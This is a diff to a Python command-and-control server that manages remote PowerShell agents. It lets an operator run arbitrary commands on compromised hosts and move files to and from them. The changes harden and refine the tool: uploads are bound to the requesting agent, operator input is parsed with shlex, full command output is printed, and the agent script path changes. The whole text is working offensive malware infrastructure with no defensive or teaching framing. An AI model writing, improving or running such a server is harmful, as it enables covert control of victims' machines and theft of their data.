@@ -26,7 +26,8 @@ import uuid
 import socket
 import argparse
 import base64
-from urllib.parse import urlparse
+import shlex
+from urllib.parse import unquote, urlparse
 
 # ---------------------------------------------------------------------------
 # Global state
@@ -35,7 +36,7 @@ _agents_lock = threading.Lock()
 _agents = {}          # agent_id -> agent dict
 
 _pending_uploads_lock = threading.Lock()
-_pending_uploads = {}   # task_id -> server file path (for upload: server->agent)
+_pending_uploads = {}   # task_id -> upload metadata (for upload: server->agent)
 
 _pending_downloads_lock = threading.Lock()
 _pending_downloads = {}  # task_id -> save path on server (for download: agent->server)
@@ -104,13 +105,17 @@ class C2Handler(http.server.BaseHTTPRequestHandler):
             parts = path.split("/")
             # /api/serve_file/{agent_id}/{task_id}/{filename}
             if len(parts) >= 6:
-                agent_id, task_id, filename = parts[3], parts[4], parts[5]
+                agent_id, task_id, filename = parts[3], parts[4], unquote(parts[5])
                 with _pending_uploads_lock:
-                    filepath = _pending_uploads.pop(task_id, None)
-                if filepath is None or not os.path.isfile(filepath):
+                    upload = _pending_uploads.get(task_id)
+                    if upload and upload["agent_id"] == agent_id:
+                        _pending_uploads.pop(task_id, None)
+                    else:
+                        upload = None
+                if upload is None or not os.path.isfile(upload["path"]):
                     self._send_json(404, {"error": "file not found"})
                     return
-                with open(filepath, "rb") as f:
+                with open(upload["path"], "rb") as f:
                     data = f.read()
                 b64 = base64.b64encode(data).decode()
                 self._send_json(200, {"filename": filename, "data": b64})
@@ -180,8 +185,8 @@ class C2Handler(http.server.BaseHTTPRequestHandler):
                     _agents[agent_id]["last_seen"] = time.time()
                 tid = data.get("task_id", "?")
                 result = data.get("result", "")
-                preview = result[:200] + "..." if len(result) > 200 else result
-                print(f"\r[*] Result from {agent_id} (task {tid}): {preview}          ")
+                print(f"\r[*] Result from {agent_id} (task {tid}):")
+                print(result, end="" if result.endswith("\n") else "\n")
                 self._send_json(200, {"status": "ok"})
             except Exception as e:
                 self._send_json(400, {"error": str(e)})
@@ -243,8 +248,8 @@ def operator_cli():
             if not line:
                 continue
 
-            parts = line.split()
-            cmd = parts[0].lower()
+            raw_parts = line.split(maxsplit=1)
+            cmd = raw_parts[0].lower()
 
             if cmd == "help":
                 print(
@@ -277,7 +282,15 @@ def operator_cli():
                                 f"{a['ip']:<16} {a['user']:<16} {age}s ago"
                             )
 
-            elif cmd == "use" and len(parts) >= 2:
+            elif cmd == "use":
+                try:
+                    parts = shlex.split(line)
+                except ValueError as e:
+                    print(f"Parse error: {e}")
+                    continue
+                if len(parts) < 2:
+                    print("Usage: use <id>")
+                    continue
                 aid = parts[1]
                 with _agents_lock:
                     if aid in _agents:
@@ -297,7 +310,7 @@ def operator_cli():
                 if not current:
                     print("Select an agent first: use <id>")
                     continue
-                command = line[len("exec"):].strip()
+                command = raw_parts[1].strip() if len(raw_parts) > 1 else ""
                 if not command:
                     print("Usage: exec <command>")
                     continue
@@ -312,6 +325,11 @@ def operator_cli():
             elif cmd == "download":
                 if not current:
                     print("Select an agent first: use <id>")
+                    continue
+                try:
+                    parts = shlex.split(line)
+                except ValueError as e:
+                    print(f"Parse error: {e}")
                     continue
                 if len(parts) < 2:
                     print("Usage: download <path_on_agent> [save_as]")
@@ -334,6 +352,11 @@ def operator_cli():
                 if not current:
                     print("Select an agent first: use <id>")
                     continue
+                try:
+                    parts = shlex.split(line)
+                except ValueError as e:
+                    print(f"Parse error: {e}")
+                    continue
                 if len(parts) < 2:
                     print("Usage: upload <server_file> [agent_dest]")
                     continue
@@ -347,7 +370,10 @@ def operator_cli():
                 agent_dest = parts[2] if len(parts) >= 3 else filename
                 tid = uuid.uuid4().hex[:8]
                 with _pending_uploads_lock:
-                    _pending_uploads[tid] = server_file
+                    _pending_uploads[tid] = {
+                        "agent_id": current,
+                        "path": server_file,
+                    }
                 with _agents_lock:
                     _agents[current]["tasks"].append(
                         {"id": tid, "type": "upload", "filename": filename,
@@ -400,12 +426,12 @@ def main():
     parser.add_argument(
         "--script",
         default=None,
-        help="Path to agent.ps1 (default: ../agent/agent.ps1)",
+        help="Path to agent script (default: ./script.ps1)",
     )
     args = parser.parse_args()
 
     base_dir = os.path.dirname(os.path.abspath(__file__))
-    _script_path = args.script or os.path.join(base_dir, "..", "agent", "agent.ps1")
+    _script_path = args.script or os.path.join(base_dir, "script.ps1")
     if not os.path.isfile(_script_path):
         print(f"[!] Agent script not found at {_script_path}")
         return
